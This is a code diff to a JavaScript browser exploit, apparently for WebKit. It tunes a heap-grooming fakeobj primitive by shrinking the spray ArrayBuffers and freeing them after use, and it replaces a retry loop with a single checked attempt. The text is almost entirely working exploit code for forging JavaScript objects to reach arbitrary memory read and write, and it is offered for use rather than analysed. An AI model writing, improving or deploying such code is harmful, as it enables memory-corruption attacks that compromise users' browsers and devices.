@@ -422,13 +422,14 @@ var arw = {
     logger.info('addrof works !!');
 
     // === SSV-BASED FAKEOBJ (from wobkot userland.js — different grooming from core.js) ===
+    var _fakeobj_spray = null;
     function fakeobj(addr) {
       var crafted = new Array(0x10000);
       var spray = new Array(crafted.length - 3);
       var i = 0;
       spray[i++] = BigInt(1);
-      spray[i++] = new ArrayBuffer(0x400000);
-      spray[i++] = new ArrayBuffer(0x400000);
+      spray[i++] = new ArrayBuffer(0x200000);
+      spray[i++] = new ArrayBuffer(0x200000);
       for (; i < spray.length; i++) spray[i] = {};
       crafted[0] = spray;
       crafted[1] = {};
@@ -449,6 +450,7 @@ var arw = {
         throw new Error('fakeobj failed !! length=' + corrupted.length);
       }
       history.replaceState(null, '');
+      _fakeobj_spray = spray;
       return corrupted[2];
     }
 
@@ -474,38 +476,27 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr: ' + fake_addr);
 
-    var FAKEOBJ_RETRIES = 3;
-    var fake = null;
-    var fakeobj_ok = false;
-    for (var attempt = 0; attempt < FAKEOBJ_RETRIES && !fakeobj_ok; attempt++) {
-      if (attempt > 0) logger.info('fakeobj retry ' + (attempt + 1) + '/' + FAKEOBJ_RETRIES + '...');
-      else logger.info('Attempting fakeobj...');
-      try {
-        fake = fakeobj(fake_addr);
-      } catch (e) {
-        logger.warn('fakeobj attempt ' + (attempt + 1) + ' threw: ' + e.message);
-        continue;
-      }
-      logger.debug('fakeobj returned type=' + typeof fake + ' isArray=' + Array.isArray(fake));
-
-      var dummy = new Uint32Array(9);
-      var results = new Array(2);
-      for (var fi = 0; fi < results.length; fi++) {
-        var arr = fi == 0 ? fake : dummy;
-        results[fi] = arr[6];
-      }
-
-      logger.debug('fake[6]=' + results[0] + ' victim.byteLength=' + arw.victim.byteLength);
-      if (results[0] === arw.victim.byteLength) {
-        fakeobj_ok = true;
-        logger.info('fakeobj succeeded on attempt ' + (attempt + 1) + ' !!');
-      } else {
-        logger.warn('fakeobj miss: fake[6]=' + results[0] + ' expected=' + arw.victim.byteLength + ' (attempt ' + (attempt + 1) + ')');
-      }
+    logger.info('Attempting fakeobj...');
+    var fake = fakeobj(fake_addr);
+    // release spray ArrayBuffers to free ~4MB
+    if (_fakeobj_spray) {
+      for (var ci = 0; ci < _fakeobj_spray.length; ci++) _fakeobj_spray[ci] = null;
+      _fakeobj_spray = null;
     }
-    if (!fakeobj_ok) {
-      throw new Error('fakeobj failed after ' + FAKEOBJ_RETRIES + ' attempts. Restart browser and retry.');
+    logger.debug('fakeobj returned type=' + typeof fake + ' isArray=' + Array.isArray(fake));
+
+    var dummy = new Uint32Array(9);
+    var results = new Array(2);
+    for (var fi = 0; fi < results.length; fi++) {
+      var arr = fi == 0 ? fake : dummy;
+      results[fi] = arr[6];
     }
+
+    logger.debug('fake[6]=' + results[0] + ' victim.byteLength=' + arw.victim.byteLength);
+    if (results[0] !== arw.victim.byteLength) {
+      throw new Error('Unexpected victim length: ' + results[0] + ' != ' + arw.victim.byteLength + '. Restart browser and retry.');
+    }
+    logger.info('fakeobj succeeded !!');
 
     for (var i = 0; i < 2; i++) {
       var arr = i == 0 ? fake : dummy;
